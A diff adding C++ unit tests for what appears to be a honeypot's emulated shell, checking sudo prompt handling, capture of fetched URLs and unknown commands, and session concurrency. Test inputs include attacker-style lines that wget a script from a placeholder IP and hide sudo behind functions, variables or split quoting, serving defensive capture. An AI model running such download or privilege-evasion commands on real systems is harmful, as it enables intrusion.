@@ -6,9 +6,13 @@
 
 #include <gtest/gtest.h>
 
+#include <algorithm>
+#include <atomic>
+#include <chrono>
 #include <filesystem>
 #include <memory>
 #include <string>
+#include <thread>
 #include <vector>
 
 namespace {
@@ -747,6 +751,131 @@ TEST(Shell, HeldSudoInALoopPromptsPerIteration) {
     EXPECT_NE(std::string::npos, first.find("root\n")) << first;
     EXPECT_NE(std::string::npos, first.find("[sudo] password for deploy: ")) << first;
     EXPECT_EQ("root\n", run(sh, "deploy-password"));
+}
+
+// What ran before a held sudo is captured at the prompt, not after the
+// password: Ctrl-C or a disconnect there must not lose the prefix's
+// URLs and unknown commands, and the replay must not report them a
+// second time.
+TEST(Shell, HeldSudoPrefixCaptureAtPromptAndReplayDeduplicates) {
+    auto sh = shell("deploy");
+    const auto prompted =
+        sh.execute("wget http://198.51.100.7/a.sh; nosuchcmdxyz; sudo id | cat; echo after");
+    EXPECT_NE(std::string::npos, prompted.output.find("[sudo] password for deploy: "))
+        << prompted.output;
+    ASSERT_EQ(1U, prompted.urls.size());
+    EXPECT_EQ("http://198.51.100.7/a.sh", prompted.urls.front());
+    ASSERT_EQ(1U, prompted.unknown_commands.size());
+    EXPECT_EQ("nosuchcmdxyz", prompted.unknown_commands.front());
+
+    const auto answered = sh.execute("deploy-password");
+    EXPECT_NE(std::string::npos, answered.output.find("uid=0(root)")) << answered.output;
+    EXPECT_NE(std::string::npos, answered.output.find("after")) << answered.output;
+    EXPECT_TRUE(answered.urls.empty()) << "prefix URL reported twice";
+    EXPECT_TRUE(answered.unknown_commands.empty()) << "prefix unknown reported twice";
+}
+
+// The same URL fetched before and after the held sudo is two captures:
+// deduplication removes the replayed prefix occurrence, not the real
+// second fetch.
+TEST(Shell, HeldSudoReplayKeepsASecondFetchOfTheSameUrl) {
+    auto sh = shell("deploy");
+    const auto prompted =
+        sh.execute("wget http://198.51.100.7/a.sh; sudo id | cat; wget http://198.51.100.7/a.sh");
+    ASSERT_EQ(1U, prompted.urls.size());
+    const auto answered = sh.execute("deploy-password");
+    ASSERT_EQ(1U, answered.urls.size());
+    EXPECT_EQ("http://198.51.100.7/a.sh", answered.urls.front());
+}
+
+// A held line whose replay takes another path and never reaches the
+// sudo it was muted for must not swallow the replay's output in
+// silence: what the divergent path printed is shown.
+TEST(Shell, HeldSudoReplayThatMissesItsOrdinalShowsOutput) {
+    auto sh = shell("deploy");
+    // No timestamp yet, so `sudo -n` fails and the line reaches the
+    // prompting sudo. The password sets the timestamp, so on the
+    // replay `sudo -n` succeeds and the held sudo is never reached.
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(sh,
+                  "if sudo -n true 2>/dev/null; then echo diverged; "
+                  "else sudo id | cat; fi"));
+    const std::string out = run(sh, "deploy-password");
+    EXPECT_NE(std::string::npos, out.find("diverged")) << out;
+}
+
+// Sixteen sessions sleeping must not starve everyone else: sleep does
+// not hold an interpreter slot, and answering a sudo prompt (the
+// wrapped command, and a held line's replay) is never dropped for
+// contention the way an ordinary line can be.
+TEST(Shell, SleepingSessionsDoNotStarveSudoOrOtherLines) {
+    auto held = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ", run(held, "sudo whoami | cat; echo held-after"));
+    auto wrapped = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ", run(wrapped, "sudo whoami; echo wrapped-after"));
+
+    std::atomic<int> started{0};
+    std::vector<std::thread> sleepers;
+    sleepers.reserve(arapuca::limits::kMaxConcurrentShells);
+    for (std::ptrdiff_t i = 0; i < arapuca::limits::kMaxConcurrentShells; ++i) {
+        sleepers.emplace_back([&started] {
+            auto sh = shell();
+            started.fetch_add(1);
+            (void)sh.execute("sleep 6; echo slept");
+        });
+    }
+    while (started.load() < arapuca::limits::kMaxConcurrentShells) {
+        std::this_thread::sleep_for(std::chrono::milliseconds{10});
+    }
+    // Let every sleeper reach its sleep.
+    std::this_thread::sleep_for(std::chrono::milliseconds{500});
+
+    const auto began = std::chrono::steady_clock::now();
+    const std::string held_out = run(held, "deploy-password");
+    const std::string wrapped_out = run(wrapped, "deploy-password");
+    auto other = shell();
+    const std::string other_out = run(other, "echo prompt");
+    const auto elapsed = std::chrono::duration_cast<std::chrono::milliseconds>(
+        std::chrono::steady_clock::now() - began);
+
+    EXPECT_NE(std::string::npos, held_out.find("root\n")) << held_out;
+    EXPECT_NE(std::string::npos, held_out.find("held-after")) << held_out;
+    EXPECT_NE(std::string::npos, wrapped_out.find("root\n")) << wrapped_out;
+    EXPECT_NE(std::string::npos, wrapped_out.find("wrapped-after")) << wrapped_out;
+    EXPECT_EQ("prompt\n", other_out);
+    EXPECT_LT(elapsed, std::chrono::milliseconds{4000}) << elapsed.count() << "ms";
+
+    for (auto& sleeper : sleepers) {
+        sleeper.join();
+    }
+}
+
+// A sudo reached through a function or a variable defined on an
+// earlier line, or quoted into pieces, still holds its line
+// correctly: the snapshot gate that skips lines without sudo must
+// not skip those.
+TEST(Shell, IndirectSudoStillHoldsItsLine) {
+    auto by_function = shell("deploy");
+    run(by_function, "f() { echo A >> /tmp/x; sudo id | cat; echo after; }");
+    EXPECT_EQ("[sudo] password for deploy: ", run(by_function, "f"));
+    const std::string function_out = run(by_function, "deploy-password");
+    EXPECT_NE(std::string::npos, function_out.find("uid=0(root)")) << function_out;
+    EXPECT_EQ("A\n", run(by_function, "cat /tmp/x"));
+
+    auto by_variable = shell("deploy");
+    run(by_variable, "x=sudo");
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(by_variable, "echo A >> /tmp/x; $x id | cat; echo after"));
+    const std::string variable_out = run(by_variable, "deploy-password");
+    EXPECT_NE(std::string::npos, variable_out.find("uid=0(root)")) << variable_out;
+    EXPECT_EQ("A\n", run(by_variable, "cat /tmp/x"));
+
+    auto quoted = shell("deploy");
+    EXPECT_EQ("[sudo] password for deploy: ",
+              run(quoted, "echo A >> /tmp/x; 'su'do id | cat; echo after"));
+    const std::string quoted_out = run(quoted, "deploy-password");
+    EXPECT_NE(std::string::npos, quoted_out.find("uid=0(root)")) << quoted_out;
+    EXPECT_EQ("A\n", run(quoted, "cat /tmp/x"));
 }
 
 TEST(Shell, AptNeedsRoot) {
